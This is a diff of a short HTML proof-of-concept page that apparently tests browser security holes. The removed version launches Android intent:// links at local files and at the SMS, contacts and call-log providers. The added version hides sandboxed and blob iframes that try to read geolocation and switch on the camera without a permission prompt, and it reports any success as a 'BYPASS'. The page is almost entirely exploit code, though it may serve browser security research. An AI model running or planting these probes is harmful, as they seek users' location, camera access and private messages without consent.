@@ -1,14 +1,19 @@
-<!DOCTYPE html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>intent file read</title></head><body>
-<button onclick="run()">intent:// file read</button><pre id="o"></pre>
+<!DOCTYPE html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>sandbox bypass</title></head><body>
+<button onclick="run()">Sandbox iframe geo + camera</button><pre id="o"></pre>
 <script>
+const o=document.getElementById('o');
+window.addEventListener('message',e=>{
+  if(e.data.geo!==undefined)o.textContent+=(e.data.geo?'!! GEO BYPASS: '+e.data.lat:'geo blocked: '+e.data.err)+'\n';
+  if(e.data.cam!==undefined)o.textContent+=(e.data.cam?'!! CAMERA BYPASS tanpa prompt':'cam blocked: '+e.data.err)+'\n';
+});
 function run(){
-  ['file:///sdcard/Download/','file:///proc/self/cmdline','file:///etc/hosts',
-   'content://com.android.contacts/contacts','content://sms/','content://call_log/calls'
-  ].forEach(u=>{
-    const a=document.createElement('a');
-    a.href='intent://#Intent;action=android.intent.action.VIEW;data='+encodeURIComponent(u)+';end';
-    a.click();
-    document.getElementById('o').textContent+='intent → '+u+'\n';
-  });
+  const f=document.createElement('iframe');f.sandbox='allow-scripts';
+  f.srcdoc=`<script>navigator.geolocation.getCurrentPosition(p=>parent.postMessage({geo:true,lat:p.coords.latitude},'*'),e=>parent.postMessage({geo:false,err:e.message},'*'),{timeout:5000})<\
+/script>`;
+  f.style.display='none';document.body.appendChild(f);
+  const h=`<script>(async()=>{try{const s=await navigator.mediaDevices.getUserMedia({video:true});parent.postMessage({cam:true},'*');s.getTracks().forEach(t=>t.stop())}catch(e){parent.postMes
+sage({cam:false,err:e.message},'*')}})()</script>`;
+  const f2=document.createElement('iframe');f2.src=URL.createObjectURL(new Blob([h],{type:'text/html'}));f2.style.display='none';document.body.appendChild(f2);
+  o.textContent+='testing...\n';
 }
 </script></body></html>
